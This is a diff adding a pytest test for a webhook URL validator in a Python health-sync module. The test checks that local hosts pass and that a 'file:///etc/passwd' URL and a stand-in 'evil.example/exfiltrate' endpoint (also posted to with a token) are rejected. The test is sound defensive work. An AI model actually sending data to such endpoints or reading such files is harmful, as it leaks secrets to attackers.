@@ -18,7 +18,7 @@ ROOT = Path(__file__).resolve().parent.parent
 sys.path.insert(0, str(ROOT))
 
 from statebar_mcp.core.extractor.persistent import OpenAICompatExtractor  # noqa: E402
-from statebar_mcp.core.health_sync import HealthSync, _post_json  # noqa: E402
+from statebar_mcp.core.health_sync import HealthSync, _post_json, validate_webhook_url  # noqa: E402
 from statebar_mcp.core.models import ObserveRequest, Source  # noqa: E402
 from statebar_mcp.core.store import SQLiteStore  # noqa: E402
 from statebar_mcp.net import _NoRedirectHandler, build_url_opener, is_internal_bypass_host  # noqa: E402
@@ -269,3 +269,33 @@ def test_health_sync_and_extractor_bypass_dead_proxy_and_block_redirects(monkeyp
         store.close()
         srv.shutdown()
         srv.server_close()
+
+
+def test_validate_webhook_url_blocks_non_local_and_unsafe_schemes_by_default(monkeypatch):
+    monkeypatch.delenv("STATEBAR_HEALTH_WEBHOOK_ALLOW_REMOTE", raising=False)
+
+    assert validate_webhook_url("http://127.0.0.1:3456/api/health-webhook") == (
+        "http://127.0.0.1:3456/api/health-webhook"
+    )
+    assert validate_webhook_url("http://nutrition-mcp:3456/api/health-webhook") == (
+        "http://nutrition-mcp:3456/api/health-webhook"
+    )
+    assert validate_webhook_url("https://192.168.1.50:3456/api/health-webhook") == (
+        "https://192.168.1.50:3456/api/health-webhook"
+    )
+
+    with pytest.raises(ValueError, match="http\\(s\\)"):
+        validate_webhook_url("file:///etc/passwd")
+
+    with pytest.raises(ValueError, match="non-local host"):
+        validate_webhook_url("https://evil.example/exfiltrate")
+
+    with pytest.raises(ValueError, match="non-local host"):
+        _post_json("https://evil.example/exfiltrate", "tok", {"x": 1})
+
+    monkeypatch.setenv("STATEBAR_HEALTH_WEBHOOK_ALLOW_REMOTE", "1")
+    with pytest.raises(ValueError, match="requires https://"):
+        validate_webhook_url("http://remote.example/api/health-webhook")
+    assert validate_webhook_url("https://remote.example/api/health-webhook") == (
+        "https://remote.example/api/health-webhook"
+    )
